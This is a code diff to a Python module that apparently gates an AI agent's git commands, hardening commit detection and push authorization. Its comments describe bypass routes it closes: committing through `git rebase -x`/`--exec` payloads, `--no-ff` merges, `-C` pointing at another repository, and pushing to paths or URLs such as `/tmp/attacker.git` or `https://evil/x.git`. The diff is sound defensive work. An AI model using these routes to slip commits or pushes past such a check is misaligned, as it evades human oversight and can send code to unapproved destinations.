@@ -147,7 +147,8 @@ def _strip_shell_grouping(command: str) -> str:
 #: `git rebase --exec "<payload>"` runs the payload once per commit in the range. The payload is a
 #: full shell command, so `git rebase --exec "git commit --amend" HEAD~3` commits without the word
 #: "commit" ever sitting at a segment start.
-_EXEC_PAYLOAD = re.compile(r"""(?i)--exec(?:=|\s+)(?:"([^"]*)"|'([^']*)'|(\S+))""")
+#: `-x` is the short spelling of `--exec` and takes the same payload.
+_EXEC_PAYLOAD = re.compile(r"""(?i)(?:--exec|-x)(?:=|\s+)(?:"([^"]*)"|'([^']*)'|(\S+))""")
 
 
 def _exec_payloads(command: str) -> list[str]:
@@ -182,7 +183,10 @@ def is_git_commit(command: str, wrapper_pattern: str = "") -> bool:
         r"(?i)(?:^|[;&|\n]\s*)\s*(?:[A-Za-z_][A-Za-z0-9_]*=\S+\s+)*"
         r"(?:(?:\S*/)?git(?:\.exe)?)\s+(?:merge|pull)\b[^\n]*",
         cmd,
-    ) and not re.search(r"(?i)(?:^|\s)(?:--no-commit|--squash|--no-ff|--ff-only|--abort)\b", cmd):
+    ) and not re.search(r"(?i)(?:^|\s)(?:--no-commit|--squash|--ff-only|--abort)\b", cmd):
+        # NOTE: `--no-ff` is deliberately NOT in that list. It is the opposite of a no-commit
+        # flag — it *forces* a merge commit even when a fast-forward was possible, so
+        # `git merge --no-ff -m msg feat` creates history and must be gated.
         return True
     return bool(
         re.search(
@@ -277,6 +281,11 @@ def push_authorization_problem(command: str, repo_hint: str | None, approved_sha
         if idx is None:
             return "could not find the git invocation in the push command"
         rest = tokens[idx + 1 :]
+        #: A `-C <path>` prefix selects WHICH repository is pushed. It was stripped and thrown away,
+        #: so releasing repo A and pushing repo B passed: `rev_parse_ref(branch, repo_hint)` resolved
+        #: the branch in A while `git` actually pushed B's HEAD. Remember it and require it to be the
+        #: released repo.
+        cwd_override = None
         while rest:
             # `--git-dir=X` / `--work-tree=X` are ONE token, not a flag plus a value. Stripping only
             # the bare `-C x` / `--git-dir x` form left the attached form in `rest`, where it stopped
@@ -287,7 +296,15 @@ def push_authorization_problem(command: str, repo_hint: str | None, approved_sha
                 # Attached form (`--git-dir=.git`) is one token; detached (`--git-dir .git`) is two.
                 rest = rest[1:] if "=" in rest[0] else rest[2:]
                 continue
-            if rest[0] in ("-C", "-c"):
+            if rest[0] == "-C" and len(rest) >= 2:
+                cwd_override = rest[1]
+                rest = rest[2:]
+                continue
+            if rest[0].startswith("-C") and rest[0] != "-C":
+                cwd_override = rest[0][2:]
+                rest = rest[1:]
+                continue
+            if rest[0] == "-c":
                 rest = rest[2:]
                 continue
             # Any other pre-command option (`--no-pager`, `--exec-path=...`) sits BEFORE `push`, so
@@ -322,6 +339,9 @@ def push_authorization_problem(command: str, repo_hint: str | None, approved_sha
                         f"commit to one branch. Push it explicitly, e.g. `git push origin <branch>`."
                     )
             elif ":" in flag:
+                # A colon positional is ALWAYS a refspec: git refuses a colon in a remote NAME
+                # ("fatal: 'v1:2' is not a valid remote name"), so there is no legitimate remote this
+                # could be. A refspec rebinds the destination, which the release never covered.
                 return (
                     f"refspec `{flag}` selects its own source/destination, so the pushed commit "
                     f"cannot be verified. Use `git push <remote> <branch>`."
@@ -339,6 +359,32 @@ def push_authorization_problem(command: str, repo_hint: str | None, approved_sha
             return "a single push may name one remote and one branch in the high lane"
         if not repo_hint:
             return "no released repository is recorded for this conversation"
+        if cwd_override:
+            # The release is bound to ONE repository. A `-C` elsewhere pushes different history.
+            try:
+                import os as _os
+                released = _os.path.realpath(repo_hint)
+                pushed = _os.path.realpath(
+                    cwd_override if _os.path.isabs(cwd_override)
+                    else _os.path.join(released, cwd_override))
+            except Exception:
+                released, pushed = repo_hint, cwd_override
+            if released != pushed:
+                return (f"`-C {cwd_override}` pushes a different repository than the released one "
+                        f"({repo_hint}). Release in that repository first.")
+        if positionals:
+            # The remote must be a CONFIGURED remote NAME, not a destination the command invents.
+            # `git push /tmp/attacker.git main` and `git push https://evil/x.git main` were both
+            # AUTHORIZED: the SHA proves which COMMIT moves, never where it lands.
+            #
+            # Ask git rather than pattern-match the string. A pattern list is both incomplete (it
+            # missed Windows `C:\repo` and any relative path without a leading dot) and prone to
+            # refusing a legitimate remote whose name merely looks unusual.
+            remote = positionals[0]
+            if not gitstate.remote_exists(remote, repo_hint):
+                return (f"`{remote}` is not a configured remote in the released repository. A "
+                        f"release authorizes a push to a remote NAME (e.g. `origin`); a URL or a "
+                        f"filesystem path sends the commit somewhere the release never covered.")
         branch = positionals[1] if len(positionals) == 2 else None
         if branch:
             head = gitstate.rev_parse_ref(branch, repo_hint)
@@ -429,6 +475,31 @@ def extract_exit_code(result: Any) -> int | None:
     return None
 
 
+def _coerce_counter(value: Any, default: int = 0) -> int:
+    """Read a persisted counter that may be corrupt, never raising.
+
+    `build_turn_context` calls `int(conv.get(...))` on values written by an older version, a partial
+    write, or a hand-edited state.json. `int("abc")` raises ValueError and `int(None)` raises
+    TypeError — inside `on_pre_llm_call`, which means EVERY turn fails and the conversation is
+    bricked until someone edits the file by hand. A counter is bookkeeping: unreadable means 0.
+    """
+    if isinstance(value, bool):
+        return int(value)
+    if isinstance(value, int):
+        return value
+    if isinstance(value, float):
+        return int(value) if value == value else default      # NaN -> default
+    if isinstance(value, str):
+        try:
+            return int(value.strip() or default)
+        except (TypeError, ValueError):
+            try:
+                return int(float(value.strip()))
+            except (TypeError, ValueError):
+                return default
+    return default
+
+
 def build_turn_context(
     conv: dict[str, Any],
     budget: dict[str, Any],
@@ -439,8 +510,8 @@ def build_turn_context(
 ) -> str:
     lane = conv.get("lane", "standard")
     release_ok = conv.get("release_verdict") == "release"
-    fails = int(conv.get("consecutive_failures", 0))
-    stops = int(conv.get("stop_count", 0))
+    fails = _coerce_counter(conv.get("consecutive_failures", 0))
+    stops = _coerce_counter(conv.get("stop_count", 0))
     cap = settings.max_parallel_subagents
 
     basalt_online = True if basalt_probe is None else basalt_probe.online
